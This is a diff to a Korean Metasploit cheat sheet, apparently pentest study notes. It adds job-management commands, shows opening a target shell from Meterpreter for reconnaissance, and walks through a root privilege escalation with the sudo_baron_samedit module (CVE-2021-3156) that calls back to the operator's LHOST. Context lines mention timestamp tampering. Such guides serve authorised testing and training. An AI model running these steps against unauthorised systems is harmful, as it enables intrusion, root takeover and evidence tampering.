@@ -49,7 +49,8 @@ use <모듈경로>                      # 예: use exploit/multi/handler
 info                                # 현재 모듈 상세 설명
 show options                        # 필요한 옵션 확인
 show payloads                       # 이 exploit이 지원하는 페이로드 목록
-show targets                        # 지원 대상 OS/버전 목록
+show targets                        # 현재 모듈의 대상 OS·아키텍처별 실행 방식 확인
+check                               # 모듈이 제공하는 취약성 사전 검사 (결과가 exploit 성공을 보장하지는 않음)
 
 set <옵션> <값>
 # set Rhosts <IP>
@@ -140,7 +141,11 @@ sessions -k <ID>                   # 세션 종료
 background                         # (세션 안에서) 현재 세션 백그라운드로 보내기, Ctrl+Z 도 동일
 
 sessions -u <ID>                   # 일반 shell → meterpreter 업그레이드 시도
+jobs -l                             # 백그라운드에서 실행 중인 작업 확인
+jobs -k <작업ID>                    # 지정한 작업 종료
 ```
+세션은 대상과 맺은 연결이고, 작업은 Metasploit이 백그라운드에서 실행하는 모듈이다.   
+`background`는 세션 연결을 유지한 채 `msfconsole`로 돌아간다. 로컬 exploit의 `SESSION` 옵션에는 `sessions -l`에서 확인한 기존 연결 번호를 넣는다.  
 
 ---
 
@@ -205,6 +210,48 @@ timestomp <파일>                    # 파일 타임스탬프 조작
 ```
 `meterpreter >`에서는 Meterpreter 명령을 사용한다.  
 `shell` 실행 후 `C:\...>`가 보이면 CMD, `PS C:\...>`가 보이면 PowerShell 명령을 사용한다.  
+### 대상 OS 셸 열기
+
+Meterpreter의 `getuid`는 현재 사용자 확인 명령이다. `whoami`, `id`, `sudo -V`는 대상 OS 셸에서 실행한다.
+
+```text
+# Meterpreter에서 대상 OS 셸 열기
+meterpreter > shell
+
+# 대상이 Linux일 때
+$ whoami
+$ id
+$ sudo -V
+$ cat /etc/os-release
+
+# 대상 OS 셸을 닫고 Meterpreter로 복귀
+$ exit
+```
+
+### 기존 세션을 이용한 Sudo 권한 상승
+
+대상에서 확인한 Sudo 버전과 배포판을 취약점 자료 및 모듈의 `info`와 대조한다. 버전 문자열만으로 취약 여부를 확정하지 않는다. `sudo_baron_samedit`은 CVE-2021-3156에 해당하는 로컬 exploit 모듈이다.
+
+Meterpreter로 돌아온 뒤 `background`로 `msfconsole`에 복귀하여 실행한다.
+
+```text
+# Sudo 관련 모듈 검색 및 적용 조건 확인
+search sudo
+use exploit/linux/local/sudo_baron_samedit
+info
+show targets
+show options
+
+# 이미 연결된 대상 세션과 새 연결을 받을 주소 지정
+set SESSION <세션ID>
+set LHOST <내IP>
+
+# 취약 가능성 검사 후 권한 상승 시도
+check
+run
+```
+
+성공해 새 세션이 열리면 5번의 `sessions -l`로 번호를 확인하고, 그 세션에서 `getuid`로 root 권한인지 확인한다.
 
 ---
 
